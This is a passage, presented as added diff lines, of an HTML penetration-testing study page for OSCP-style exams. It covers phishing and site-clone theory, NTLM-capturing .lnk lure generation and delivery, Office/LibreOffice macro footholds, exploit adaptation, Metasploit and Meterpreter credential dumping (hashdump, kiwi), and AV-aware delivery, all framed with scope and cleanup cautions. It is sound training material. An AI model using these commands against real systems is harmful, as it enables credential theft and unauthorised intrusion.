+<div class="guide-step"><strong>In transit</strong><p>Basic authentication over plain HTTP is observable on the lab path. Do not reuse a real credential or expose the receiver on unrelated interfaces.</p></div>
+<div class="guide-step"><strong>If it fails</strong><p>Check route, bind address, port, exact upload endpoint, multipart field, shell quoting, file size, and proxy behavior in that order.</p></div>
+<div class="guide-step"><strong>After</strong><p>Compare hashes, stop the receiver, review the isolated folder, and remove the temporary credential and listener.</p></div>
+</div></div></details>
+</div></details>
+<p class="oscp-safety-inline"><strong>Excluded from the default exam workflow:</strong> credential lures and authentication capture require a case-specific functional and policy review. See <a href="oscp-tool-safety.html">OSCP tool safety</a>.</p>
+<details class="block sub operator-card lab-review-only"><summary id="shells-and-transfer-credential-phishing">Credential phishing / site clone (concept)</summary><div class="operator-card-body">
+<p class="note">Client-side attack theory for authorised engagements. The point is a convincing same-look login page on infrastructure you control, reached only through an in-scope, non-spoofed delivery path (OSCP forbids sender spoofing). Validate scope and rules of engagement first.</p>
+<ul><li><strong>Clone.</strong> Toolkits (e.g. SET&rsquo;s Credential Harvester / site-clone) mirror a target login page and host it locally so submitted credentials are recorded to a file instead of forwarded. Study it as a method; its use depends on the current exam/engagement scope.</li><li><strong>Deliver.</strong> Reuse the legitimate in-scope sender path already documented for lure delivery &mdash; never spoof a sender. The link points at your hosted clone.</li><li><strong>Prove and stop.</strong> One captured test credential that you then validate is the finding; avoid collecting more identities than the proof needs, and take the clone down afterwards.</li></ul>
+<p class="note">See the in-scope <code>swaks</code> lure delivery on this page and <a href="study.html#nav-client">Client-side attacks</a>.</p>
+</div></details>
+<details class="block sub operator-card lab-review-only" data-exam-restriction="manual-review"><summary id="shells-and-transfer-client-side-lnk-library-ms">Client-side (.lnk / Library-ms)</summary><div class="operator-card-body">
+<pre>
+<span class="lab-review-marker">Authorized-lab reference only; not a default OSCP exam recipe.</span>
+<code># Only when an assigned objective explicitly requires client interaction.
+# Do not invent a sender identity, spoof, or poison traffic. Use only a legitimate
+# in-scope sender explicitly supplied or recovered for the assigned objective.
+# CONTROLLED PRACTICE LAB ONLY: not a default OSCP exam technique.
+# Only a genuine client connection might yield a NetNTLMv2 response;
+# Responder -A by itself does not capture a credential or prove access.
+# 1) Analyze name-resolution requests; verify all active servers and their side effects:
+sudo responder -I tun0 -A    # no name-resolution poisoning; check enabled servers before running
+# 2) generate lure files with ntlm_theft (git clone github.com/Greenwolf/ntlm_theft — not in Kali):
+#    -g all includes the .lnk AND the .library-ms (-g lnk makes only the .lnk):
+python3 ntlm_theft.py -g all -s $LHOST -f lure
+# 3) deliver ONLY through a legitimate in-scope path (never spoof a sender):
+swaks --to victim@dom --from $FROM --attach @lure/lure.lnk --server "$IP" --body @body.txt
+# 4) crack the captured hash:  hashcat -m 5600 captured.txt /usr/share/wordlists/rockyou.txt   # only if decompressed and present</code>
+</pre>
+<div class="callout warn"><strong>Review required:</strong> keep this out of the default OSCP path. Use it only when the assigned objective explicitly supplies a legitimate client-interaction scenario; never spoof an identity or poison name resolution.</div>
+<div class="guide-grid">
+<div class="guide-step"><strong>Prerequisite gate</strong><p>Confirm an explicitly assigned client interaction, a legitimate in-scope sender or recovered account, a permitted delivery route, the expected file type, and a callback address reachable from the client.</p></div>
+<div class="guide-step"><strong>Delivery evidence</strong><p>Mail acceptance or a successful upload proves only delivery to a service. Use a benign canary first and distinguish accepted, downloaded, opened, and executed.</p></div>
+<div class="guide-step"><strong>Callback failure</strong><p>Check whether the file was opened, WebDAV/SMB reachability, Windows zone or Mark-of-the-Web behavior, shortcut target quoting, payload architecture, endpoint protection, and the return route.</p></div>
+<div class="guide-step"><strong>Cleanup</strong><p>Stop the temporary share/listener, remove only your staged artifacts, preserve the delivery timestamp and logs needed for the report, and avoid persistence.</p></div>
+</div>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-word-macro">Microsoft Word macro gate</summary><div class="operator-card-body">
+<div class="callout warn"><strong>Conditional client-side path:</strong> use only when an assigned objective genuinely involves a document opened by an in-scope client. A delivered or opened file does not prove that its macro executed.</div>
+<ol><li>Identify the client and delivery path. A normal <code>.docx</code> does not preserve VBA macros; choose the macro-capable format (<code>.docm</code>/<code>.dotm</code>) required by the observed workflow.</li>
+<li>Test a harmless, visible canary in the same document format and opening path before attempting a callback. Distinguish server acceptance, user download, Word opening, macro execution, and network egress.</li>
+<li>Check Protected View, Mark of the Web, Trust Center policy, and the installed Office version. Current Office commonly blocks internet-origin macros; do not assume an “Enable Content” click exists.</li>
+<li>If execution is proved but the callback fails, revisit command quoting, architecture, egress and handler pairing. Record the exact file and trigger; remove only your staged artifacts.</li></ol>
+<p class="note">Primary reference: <a href="https://learn.microsoft.com/en-us/microsoft-365-apps/security/internet-macros-blocked">Microsoft: macros from the internet</a>. Keep Office and LibreOffice behavior separate.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="shells-and-transfer-libreoffice-odt-macro">LibreOffice / ODT macro</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Only when an assigned objective explicitly requires client interaction.
+# Macro-enabled ODT for a client-side foothold where documents are opened
+# Tools &gt; Macros; body runs Shell("cmd /c ...") on open</code>
+</pre>
+<div class="callout warn"><strong>Review required:</strong> this is a client-interaction technique, not routine service exploitation. Use only for an explicitly assigned objective; otherwise reserve it for authorized training labs.</div>
+<p class="note"><strong>Prerequisites:</strong> a document type that actually preserves macros, user interaction, macro execution permitted by the installed suite and policy, an OS-appropriate command, and a reachable callback. An uploaded or opened document is not proof that its macro ran. Start with a harmless marker, record the exact trigger, then troubleshoot trust prompts, macro security, shell path/quoting, architecture, endpoint protection, and egress separately.</p>
+</div></details>
+</section><section class="block operational-card-section" data-sec="exploit adaptation">
+<h2 id="exploit-adaptation">Exploit adaptation</h2><details class="study-compatibility" data-layout-ui="" data-study-modes="gxcs gxpn gxpt osep"><summary>Study relevance: GXCS · GXPN · GXPT · OSEP</summary><div><ul><li data-study-tag="gxpn"><strong>GXPN N06 · Supporting</strong><br>Related baseline material for Linux execution and shellcode; the remaining required depth is: Assembly, ABI, loader/memory and bounded shellcode foundations. <a href="study-gxpn.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/exploit-researcher-advanced-penetration-tester-gxpn">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="gxpn"><strong>GXPN N08 · Supporting</strong><br>Related baseline material for small offensive scripts; the remaining required depth is: A short scripting sequence with parsing, timeouts, reproducibility and failure handling. <a href="study-gxpn.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/exploit-researcher-advanced-penetration-tester-gxpn">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="gxcs"><strong>GXCS C05 · Supporting</strong><br>Related baseline material for executable analysis and controlled exploitation; the remaining required depth is: Static analysis through isolated execution and a bounded privileged marker task. <a href="study-gxcs.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-cyber-security-gxcs">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="gxpt"><strong>GXPT P04 · Direct</strong><br>Related baseline material for Linux-based testing tools; the remaining required depth is: Native/manual variants and tool-version failure exercises. <a href="study-gxpt.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-penetration-tester-gxpt">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="osep"><strong>OSEP O02 · Supporting</strong><br>Related baseline material for OS and programming foundation; the remaining required depth is: C#/Win32/process/architecture foundations and controlled build/run interpretation. <a href="study-osep.html#objective-map">Route status</a> · <a href="https://www.offsec.com/documentation/PEN300-Syllabus.pdf">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="osep"><strong>OSEP O04 · Prerequisite</strong><br>Related baseline material for script-host execution; the remaining required depth is: Dedicated script-host/C# execution and reflective loading cases with current runtime applicability. <a href="study-osep.html#objective-map">Route status</a> · <a href="https://www.offsec.com/documentation/PEN300-Syllabus.pdf">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li><li data-study-tag="osep"><strong>OSEP O08 · Prerequisite</strong><br>Related baseline material for application execution policy; the remaining required depth is: AppLocker rule evaluation and allowed-path versus bypass cases; PowerShell Constrained Language Mode (CLM) prerequisites and limits. <a href="study-osep.html#objective-map">Route status</a> · <a href="https://www.offsec.com/documentation/PEN300-Syllabus.pdf">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li></ul></div></details>
+<div class="callout"><strong>Working model:</strong> a public exploit is a hypothesis with embedded assumptions. Identify the prerequisite, repair only the mismatched assumption, and keep the original beside your edited copy.</div>
+<details class="block sub operator-card" open=""><summary id="exploit-adaptation-unfamiliar-service">Unfamiliar service or version</summary><div class="operator-card-body">
+<p class="note">Do not turn an unusual port into a guessed product. Preserve the evidence, identify the protocol and build a prerequisite matrix before selecting a proof of concept.</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># Preserve discovery evidence and compare active probes.
+nmap -Pn -sV --version-all -p "$PORT" -oA service-detail "$IP"
+nc -nv "$IP" "$PORT"
+openssl s_client -connect "$IP:$PORT" -servername "$HOST" &lt;/dev/null
+
+# Search exact product/version, then widen to product + protocol or feature.
+searchsploit --id --colour "$PRODUCT $VERSION"
+searchsploit -x EXPLOIT-ID
+searchsploit -m EXPLOIT-ID
+
+# Record before execution:
+# auth required | affected builds | endpoint/message | architecture/runtime
+# required object/config | callback direction | expected success evidence</code></pre>
+<div class="grid-2">
+<div class="panel"><h3 class="visually-hidden">Workflow steps</h3><h4>Validate identity</h4><p>Use two independent clues where possible: banner plus protocol behavior, certificate metadata, local process command line, package metadata, or an application asset. A banner can be proxied, customized, or stale.</p></div>
+<div class="panel"><h4>Bound the proof</h4><p>Read the source, change only target/callback fields, and prove the smallest observable effect first. Separate delivery, command execution, and callback routing rather than rotating payloads after one silent failure.</p></div>
+</div>
+</div></details>
+<details class="block sub operator-card"><summary id="exploit-adaptation-repair">Repair and porting</summary><div class="operator-card-body">
+<p class="command-context">Kali · Bash · inspect the copied exploit</p><pre><button class="copy" type="button">copy</button><code># Preserve and inspect before running
+searchsploit -m EXPLOIT-ID
+sed -n '1,260p' exploit.py
+python3 -m py_compile exploit.py
+file exploit binary
+checksec --file=binary</code></pre>
+<div class="callout"><strong>Native Python first; optional isolated environments second.</strong> For standard-library jobs and simple PoCs, prefer the interpreter already on Kali: <code>python3 -m http.server …</code>, <code>python3 -m py_compile exploit.py</code>, and <code>python3 exploit.py</code>. If a cloned PoC has conflicting third-party dependencies, use a prebuilt virtual environment or a dependency tool you installed and cached <em>before</em> an offline exam. <code>uv</code> remains useful for isolated tooling (<code>uvx TOOL …</code>, <code>uv run --with DEP script.py</code>), but the reference must not make a network-installed package manager a prerequisite for basic exam-day tasks. Target-side Python stays bare.</div>
+<p class="command-context">Python source edit · adapt inside the exploit, not at a shell prompt</p><pre><button class="copy" type="button">copy</button><code># Sockets consume bytes, not str
+payload = b"A" * 128
+sock.sendall(command.encode())</code></pre><p class="command-context">Kali · Bash · choose one compiler matching the target</p><pre><button class="copy" type="button">copy</button><code># Confirm the target architecture before cross-compiling
+gcc -m32 exploit.c -o exploit32
+x86_64-w64-mingw32-gcc exploit.c -o exploit64.exe -lws2_32
+i686-w64-mingw32-gcc exploit.c -o exploit32.exe -lws2_32
+
+# Recheck: IP/port/path, auth state, protocol framing, bad chars,
+# callback, offsets, shellcode length, line endings and dependencies.</code></pre>
+<details class="test-drawer command-guide"><summary id="exploit-adaptation-repair-checklist">Adaptation checklist when the PoC fails</summary><div class="details-body"><div class="guide-grid">
+<div class="guide-step"><strong>Reproduce first</strong><p>Run the unmodified PoC against its documented version or compare its request with a known-good sample. A syntax repair is different from changing the exploit primitive.</p></div>
+<div class="guide-step"><strong>Map assumptions</strong><p>Write down authentication state, route, target build, architecture, vulnerable endpoint, required object and callback direction. Test one assumption at a time.</p></div>
+<div class="guide-step"><strong>Inspect the wire</strong><p>Capture the request or use a proxy when the protocol allows it. Compare lengths, delimiters, encodings and server responses before changing offsets or payloads.</p></div>
+<div class="guide-step"><strong>Prove delivery separately</strong><p>Use a benign marker or identity command before a shell. Confirm the exploit fired, the command executed and the callback route works as three separate claims.</p></div>
+</div></div></details>
+</div></details>
+<details class="block sub operator-card"><summary id="exploit-adaptation-sources">Public exploit sources (Exploit-DB, Packet Storm, GitHub)</summary><div class="operator-card-body">
+<p class="command-context">Kali · Bash · offline mirror first, then web sources while preparing</p>
+<pre><button class="copy" type="button">copy</button><code>searchsploit "product 1.2"            # local Exploit-DB mirror; works offline
+searchsploit -x EDB-ID                # read before trusting
+searchsploit -m EDB-ID                # copy into the working directory
+searchsploit --cve 2021-41773</code></pre>
+<p class="note">Cross-check sources against each other and against the vendor advisory for the affected version range: <strong>Exploit-DB</strong> (EDB-ID, &quot;verified&quot; flag, sample app download), <strong>Packet Storm</strong> (advisories and PoCs often not mirrored in Exploit-DB &mdash; it has changed domains, so search the name plus the CVE if a bookmark breaks), and <strong>GitHub</strong> (&quot;CVE-YYYY-NNNNN poc&quot;; check stars and issues). Treat every downloaded PoC as untrusted: read it in full, look for hard-coded callbacks or destructive actions, and run it against a copy of the vulnerable version before the real target.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="exploit-adaptation-bof-fix">Adapt a memory-corruption PoC to your target</summary><div class="operator-card-body">
+<p class="note">The exam skill is adaptation, not writing an overflow from scratch. When a public PoC fails, the mismatch is almost always one of four things. Change one at a time and re-test.</p>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Memory-corruption PoC adaptation reference table</caption><thead><tr><th>What the PoC assumes</th><th>Why it differs on your target</th><th>How to confirm the right value</th></tr></thead><tbody><tr><td>Target and transport (IP, port, URI, Host header, request length)</td><td>Written for the author&rsquo;s host and build</td><td>Read the connect/request code; compare against the live service with a proxy or capture</td></tr><tr><td>Return/landing address (the module used for the jump)</td><td>Taken from the author&rsquo;s DLL build; differs by version and mitigation state</td><td>On a matching lab copy, locate a suitable instruction in a module without ASLR for that exact version; write it little-endian</td></tr><tr><td>Shellcode (callback and bad characters)</td><td>Points at the author&rsquo;s listener and excludes their bad chars, not yours</td><td>Regenerate for your handler with the bad-char set you verified for this input path</td></tr><tr><td>Offset and total length to the overwrite</td><td>Easy to break when editing the buffer</td><td>Keep offset and total length unchanged; confirm with a cyclic pattern against a debugged copy</td></tr></tbody></table></div>
+<p class="command-context">Kali · Bash · inspect and stage; weaponize only against the matching lab copy</p>
+<pre><button class="copy" type="button">copy</button><code>file exploit; python3 -m py_compile exploit.py     # runnable at all?
+grep -nE 'connect|port|Content-Length|\\x[0-9a-f]{2}' exploit.*   # find the hard-coded bits
+msf-pattern_create -l 2000                          # cyclic pattern to re-find the offset
+msf-pattern_offset -q &lt;value-in-register&gt;</code></pre>
+<p class="note">The page already lists the msfvenom bad-character line under Repair and porting &mdash; reuse it with the bad-char set you confirmed for this specific input, and keep EXITFUNC and payload length in mind. See also <a href="study.html#nav-exploit-repair">Exploit repair &amp; memory corruption</a> and <a href="workflows.html">cross-compile</a> notes.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="exploit-adaptation-metasploit">Bounded Metasploit workflow</summary><div class="operator-card-body">
+<div class="callout warn"><strong>Before the first module:</strong> write the one selected exam target in your notes. Auxiliary, Exploit, and Post modules plus Meterpreter remain confined to that machine for the entire exam. Do not use Metasploit routing, SOCKS, or port forwarding to reach another target. <code>msfvenom</code> and <code>exploit/multi/handler</code> with non-Meterpreter payloads remain separate exceptions.</div>
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled"><code>msfconsole -q
+workspace -a oscp
+spool ~/notes/msf-selected-target.log
+
+search type:exploit name:$PRODUCT platform:$OS
+info exploit/path/to/module
+use exploit/path/to/module
+show options
+show targets
+show payloads
+set RHOSTS $SELECTED_TARGET
+set RPORT $PORT
+set TARGET &lt;verified-id&gt;
+set PAYLOAD &lt;matching-os-and-architecture&gt;
+set LHOST $LHOST
+set LPORT $LPORT
+check                  # only when the module implements a safe check
+run
+sessions -l
+spool off</code></pre>
+<div class="grid-2">
+<div class="panel"><h4>Resource script</h4><pre><button class="copy" type="button">copy</button><code># Save reviewed commands as selected-target.rc
+# Then replay only against the recorded selected target:
+resource selected-target.rc</code></pre><p>Keep <code>RHOSTS</code>, target, payload, callback, and any session ID explicit. Review the file before every replay; avoid broad ranges and global target settings.</p></div>
+<div class="panel"><h4>No session?</h4><p>Re-open <code>options</code>. Separate module preconditions from target/build selection, payload OS/architecture, handler family, <code>LHOST</code> return routing, egress, endpoint protection, and process lifetime. A completed module is not proof of code execution.</p></div>
+</div>
+</div></details>
+<details class="block sub operator-card"><summary id="exploit-adaptation-msf-database">Metasploit database, workspaces and resource scripts</summary><div class="operator-card-body">
+<p class="note">Organising scan data and replaying setup is permitted framework use; it does not change the one-target rule for Auxiliary/Exploit/Post modules. Keep the selected target explicit in notes.</p>
+<p class="command-context">Kali · Bash / msfconsole · initialise once, then work per engagement</p>
+<pre><button class="copy" type="button">copy</button><code>sudo msfdb init            # first time: create and start the PostgreSQL backend
+msfconsole -q
+  db_status                # confirm "connected"
+  workspace -a oscp        # isolate this engagement; workspace oscp to switch back
+  db_nmap -sV -sC $IP      # runs nmap AND imports hosts/services into the workspace
+  hosts ; services         # review imported assets
+  services -p 445 -R       # set RHOSTS from matching services for the next module
+  # Resource script = a batch of console commands replayed verbatim:
+  makerc ~/notes/setup.rc  # record what you just typed
+  resource ~/notes/setup.rc   # replay it (or: msfconsole -r setup.rc at launch)</code></pre>
+<p class="note"><code>db_nmap</code> is just nmap with import; the scan rules under <a href="tools.html#recon-port-discovery">Port discovery</a> still apply. Resource scripts are handy for a repeatable listener/handler setup &mdash; see the <a href="tools.html#exploit-adaptation-metasploit">Bounded Metasploit workflow</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="exploit-adaptation-meterpreter-post">Meterpreter post modules (one authorised target)</summary><div class="operator-card-body">
+<p class="note">Only on the single exam target you committed to Metasploit, and never for pivoting. Treat these as bounded enumeration; a completed module is not proof of privilege.</p>
+<p class="command-context">Selected Meterpreter session · inspect the module before running it</p>
+<pre><button class="copy" type="button">copy</button><code>getuid ; sysinfo ; getprivs            # who/where am I
+hashdump                               # local SAM hashes (needs SYSTEM)
+load kiwi                              # in-memory credential material
+run post/windows/gather/enum_logged_on_users
+run post/windows/gather/checkvm
+run post/multi/recon/local_exploit_suggester   # read each suggestion, do not auto-fire
+background                             # keep the session, return to msfconsole</code></pre>
+<p class="note"><code>local_exploit_suggester</code> only lists candidates &mdash; running the suggested exploit module still counts against your one-target Metasploit allowance. See the <a href="tools.html#exploit-adaptation-metasploit">Bounded Metasploit workflow</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="exploit-adaptation-av">AV-aware delivery</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Observe controls and architecture before changing a payload
+Get-MpComputerStatus | select AntivirusEnabled,RealTimeProtectionEnabled,AMServiceEnabled
+Get-MpPreference | select DisableRealtimeMonitoring,ExclusionPath
+$env:PROCESSOR_ARCHITECTURE
+
+# Diagnose one layer at a time in an authorized lab:
+# 1 static file signature  2 script/AMSI content       3 loader/runtime
+# 4 process behavior       5 network behavior          6 architecture
+
+# Prefer a minimal payload with the correct format and architecture.
+# Do not make disabling Defender or adding broad exclusions the default.
+# Automated generation does not remove the need to understand behavior.</code></pre>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">No session? reference table</caption><thead><tr><th>Observation</th><th>Likely layer</th><th>Next discriminating check</th></tr></thead><tbody>
+<tr><td>File disappears or is quarantined before launch</td><td>Static/on-write inspection</td><td>Compare the transferred hash, protection history, file format, and the smallest benign build of the same format.</td></tr>
+<tr><td>PowerShell/script is blocked before its action</td><td>AMSI, language mode, or script policy</td><td>Record the exact error and test a harmless literal command in the same host; do not rotate encodings blindly.</td></tr>
+<tr><td>Process starts and exits immediately</td><td>Architecture, loader, runtime, arguments, or behavior</td><td>Verify x86/x64, dependencies, command line, working directory, and local execution with a benign payload.</td></tr>
+<tr><td>Execution is proven but no callback arrives</td><td>Handler mismatch or network path</td><td>Match staged/stageless and payload family, then verify listener bind address, target route, DNS, egress port, and process lifetime.</td></tr>
+</tbody></table></div>
+<div class="panel" id="exploit-adaptation-av-recovery"><h4>One controlled recovery pass</h4>
+<p>On a Windows host using Defender, inspect detection history and recent events before changing a payload. A third-party product may need its own local logs or UI; an empty Defender result is not evidence that no protection acted.</p>
+<p class="command-context">Target · PowerShell · read-only observation</p>
+<pre><button class="copy" type="button">copy</button><code>Get-MpThreatDetection
+Get-WinEvent -LogName 'Microsoft-Windows-Windows Defender/Operational' -MaxEvents 20 |
+  Select-Object TimeCreated,Id,Message</code></pre>
+<p>Choose the smallest response to the observed layer: a verified non-script command when only script content is blocked; a minimal build with the correct architecture when a known file is quarantined; or a corrected route/handler when execution succeeded. Retest with a benign marker in the same context. Preserve the original artifact and one changed variable per attempt. Do not disable protection or add broad exclusions as a default.</p>
+<p class="note">Primary reference: <a href="https://learn.microsoft.com/en-us/powershell/module/defender/get-mpthreatdetection">Microsoft Defender detection history</a>.</p></div>
+</div></details>
+</section><section class="block" data-sec="remediation">
+<h2 id="remediation">Destructive &amp; state-changing actions — remediation</h2>
+<div class="block sub">
+<p class="lede">Any command tagged <span class="tag danger">⚠ DESTRUCTIVE</span> changes or can damage target state — it adds or resets an account, reconfigures a service, writes a file, forges/persists a ticket, or can crash the box. The Exam Guide requires a reproducible attack path. This reference also uses a precise cleanup practice: record state changes and restore only your additions where possible. Discipline: <strong>capture the original value → make one change → verify the new capability → run the paired undo → record all of it</strong> (the AD-specific version is the <a href="ad.html#nav-state-change-ledger">state-change ledger</a>).</p>
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled"><code># --- common undo commands, by what you changed ---
+# added a local account / group member (Windows)
+net user pwn /del
+net localgroup Administrators pwn /del
+# reconfigured a Windows service (Server Operators, weak service perms)
+sc.exe config &lt;svc&gt; binPath= "&lt;ORIGINAL binPath you saved first&gt;" &amp;&amp; sc.exe start &lt;svc&gt;
+# AD directory edits — run the paired remove/mirror verb you saved
+impacket-rbcd -delegate-from 'FAKE$' -delegate-to 'TARGET$' -action remove -dc-ip &lt;dc&gt; dom.local/&lt;u&gt;:&lt;p&gt;
+impacket-dacledit -action remove -rights DCSync -principal &lt;u&gt; -target-dn '&lt;dn&gt;' dom.local/&lt;u&gt;:&lt;p&gt; -dc-ip &lt;dc&gt;
+# Preserve the original msDS-KeyCredentialLink values before adding a key.
+# Set ADDED_RSA_KEY to the exact added RSA key selector expected by installed bloodyAD.
+[ -n "$ADDED_RSA_KEY" ] || { echo "Set the exact added key selector first"; exit 1; }
+bloodyAD --host "$DC" -d "$DOMAIN" -u "$U" -p "$P" remove shadowCredentials "$VICTIM" --key "$ADDED_RSA_KEY"
+# Re-read the attribute and compare every remaining value with the saved baseline.
+# Never omit --key: that removes ALL KeyCredentials on the target.
+certipy template ... -write-configuration VulnTemplate.json -no-save   # ESC4 (Certipy 5): restore from the JSON Certipy saved
+impacket-addcomputer -computer-name 'FAKE$' -delete -dc-ip &lt;dc&gt; dom.local/&lt;u&gt;:&lt;p&gt;
+# Linux writable-file edits — make the .bak BEFORE you write
+cp /etc/passwd.bak /etc/passwd</code></pre>
+<div class="callout warn"><strong>Match cleanup to the state changed:</strong> an offline forged ticket is an artifact: remove the file and clear the cache/session that used it. Forging alone does not change AD. A password or machine-secret reset can disrupt access and cannot restore an unknown original secret. A shadow key, group membership or ACE is a directory edit: save the baseline and remove only your exact addition. A host-wide change or crashing kernel exploit needs a checkpoint/revert plan; a file deletion is not an undo for it.</div>
+</div>
+</section><section class="block" data-sec="access recovery">
+<h2 id="access-recovery">Access recovery</h2>
+<details class="block sub operator-card" open=""><summary id="access-recovery-minimal-recovery">Minimal recovery</summary><div class="operator-card-body">
+<pre>
+<button class="copy" type="button">copy</button>
+<code># Prefer reproducing the original access path or using an existing owned account.
+# Avoid creating administrators, SUID backdoors, or host-wide policy changes.
+# If a narrowly necessary recovery change is permitted, record the original value,
+# the exact change, and the restoration command before applying it.</code>
+</pre>
+</div></details>
+</section>
+<p class="empty hide" id="none">Nothing matches that search.</p>
+</div>
+<h2 id="runtime-workflows">Runtime and cloud handoffs</h2><p><a href="cloud-containers.html">Follow the runtime/policy workflow</a> before treating a token, socket, mount or role assignment as complete access.</p>
+<h2 id="binary-volume">Binary and forensic workflows</h2><p><a href="binary-forensics.html">64-bit stack, ROP, heap/format primitives, reversing, timelines and cryptography</a> extend the existing 32-bit and custom-exploit repair material.</p>
+<details class="page-information" data-layout-ui=""><summary>Page information &amp; tool review</summary><div class="page-help-body"><div class="maturity-banner" role="note" data-maturity="REFERENCE" aria-label="Page maturity: REFERENCE. Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target." style="margin:.4rem 0 1.1rem;display:flex;gap:.5rem;align-items:baseline;flex-wrap:wrap"><span class="study-badge">Maturity: REFERENCE</span><span class="maturity-basis" style="font-size:.8rem;color:var(--dim)">Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target.</span></div>
+<p class="oscp-safety-inline" role="note"><strong>OSCP tool check:</strong> Before using any command, classify the <em>specific function</em> against current OffSec restrictions. Spoofing, poisoning, automated exploitation and AI assistance are not exam-permitted; tool names alone are not approvals. <a href="oscp-tool-safety.html?study=pen200">OSCP tool safety &amp; correctness matrix</a> · <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">Official guide</a>.</p>
+</div></details><div class="foot">Fast operator hub. Deeper workflows are intentionally routed to focused pages to reduce scan time and duplicated mental models.</div>
+</main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script>
+const moved={'web-exploitation':'web.html','linux-privilege-escalation':'privesc.html','windows-privilege-escalation':'privesc.html','active-directory':'ad.html','credential-attacks':'credentials.html','pivoting':'pivoting.html'};
+if(location.hash){try{const id=decodeURIComponent(location.hash.slice(1));const key=Object.keys(moved).find(k=>id===k||id.startsWith(k+'-'));if(key)location.replace(moved[key]+location.hash);}catch{/* An invalid fragment must not disable the page. */}}
+const q=document.getElementById('q'),tal=document.getElementById('tal'),none=document.getElementById('none');
+const subs=[...document.querySelectorAll('.sub')],secs=[...document.querySelectorAll('section')];
+function render(){const t=q.value.trim().toLowerCase();let vis=0;subs.forEach(s=>{const show=!t||s.textContent.toLowerCase().includes(t);s.classList.toggle('hide',!show);if(show)vis++});secs.forEach(sec=>{const units=[...sec.querySelectorAll('.sub')];if(units.length)sec.classList.toggle('hide',units.every(s=>s.classList.contains('hide')))});window.__filterReveal?.(Boolean(t),subs.filter(s=>!s.classList.contains('hide')));none.classList.toggle('hide',vis>0);tal.innerHTML=`<b>${vis}</b> of <b>${subs.length}</b> blocks`;}
+q.addEventListener('input',render);render();
+</script>
+<a aria-label="Back to page start" class="back-top" href="#main-content">↑ Page start</a>
+<script src="sitemap.js"></script><script src="study-registry.js"></script><script src="study-core.js"></script><script src="study-modes.js"></script><script src="study-index.js"></script><script src="navigation.js"></script><script src="interface-enhancements.js"></script><script src="study-progress.js"></script><script src="copy.js"></script><script src="fill.js"></script><script src="collapse.js"></script><script src="codeface.js"></script>
+</body></html>
